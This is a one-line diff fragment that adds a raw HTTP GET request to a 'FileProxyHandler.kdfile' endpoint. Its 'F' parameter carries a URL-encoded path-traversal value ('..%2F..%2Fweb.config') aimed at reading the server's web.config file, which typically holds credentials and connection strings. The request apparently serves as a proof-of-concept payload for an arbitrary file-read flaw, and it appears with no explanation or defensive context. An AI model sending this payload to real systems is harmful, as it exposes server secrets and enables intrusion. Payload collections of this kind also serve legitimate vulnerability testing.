@@ -1,0 +1,1 @@
+GET /FileProxyHandler.kdfile?Area=0&F=..%2F..%2Fweb.config&Ope=SDL&Step=100000 HTTP/1.1
